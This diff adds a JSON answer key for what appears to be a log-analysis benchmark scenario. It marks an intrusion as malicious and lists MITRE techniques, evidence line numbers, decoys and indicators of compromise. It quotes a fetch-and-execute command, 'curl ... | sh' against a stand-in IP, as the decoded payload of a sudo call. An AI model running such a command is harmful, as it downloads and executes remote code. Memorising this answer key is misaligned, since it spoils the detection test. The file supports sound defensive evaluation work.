@@ -1,0 +1,76 @@
+{
+  "run_id": "encoded_command-s100",
+  "scenario": "encoded_command",
+  "seed": 100,
+  "is_malicious": true,
+  "expected_verdict": "malicious",
+  "injection_present": false,
+  "compromised_account": "deploy",
+  "techniques": [
+    {
+      "id": "T1078",
+      "name": "Valid Accounts",
+      "verified": false
+    },
+    {
+      "id": "T1059.004",
+      "name": "Command and Scripting Interpreter: Unix Shell",
+      "verified": false
+    },
+    {
+      "id": "T1027",
+      "name": "Obfuscated Files or Information",
+      "verified": false
+    }
+  ],
+  "steps": [
+    {
+      "step": 1,
+      "description": "External key-based login as 'deploy'",
+      "evidence": [
+        "auth.log:23",
+        "auth.log:24",
+        "auth.log:25",
+        "auth.log:29"
+      ]
+    },
+    {
+      "step": 2,
+      "description": "sudo runs a base64-encoded command that decodes to: curl -fsS http://192.0.2.234/s2.sh | sh",
+      "evidence": [
+        "auth.log:26",
+        "auth.log:27",
+        "auth.log:28"
+      ]
+    }
+  ],
+  "decoys": [
+    "auth.log:38",
+    "auth.log:39",
+    "auth.log:44",
+    "auth.log:45",
+    "auth.log:46",
+    "auth.log:47",
+    "nginx_access.log:153",
+    "nginx_access.log:486"
+  ],
+  "injections": [],
+  "iocs": {
+    "ips": [
+      "198.51.100.146",
+      "192.0.2.234"
+    ],
+    "users": [
+      "deploy"
+    ],
+    "domains": [],
+    "commands": [
+      "curl -fsS http://192.0.2.234/s2.sh | sh"
+    ]
+  },
+  "log_lines": {
+    "auth.log": 47,
+    "syslog": 44,
+    "nginx_access.log": 542
+  }
+}
